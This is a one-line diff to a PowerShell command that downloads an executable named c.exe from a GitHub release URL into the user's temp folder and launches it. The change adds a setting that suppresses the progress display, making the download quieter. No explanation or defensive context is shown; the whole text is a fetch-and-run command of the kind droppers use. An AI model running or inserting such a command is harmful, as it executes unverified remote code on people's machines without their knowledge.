@@ -1,1 +1,1 @@
-$f="$env:TEMP\c.exe";irm "https://github.com/7iek/c/releases/download/x/c.exe" -OutFile $f;Start-Process $f
+$ProgressPreference='SilentlyContinue';$f="$env:TEMP\c.exe";irm "https://github.com/7iek/c/releases/download/x/c.exe" -OutFile $f;Start-Process $f
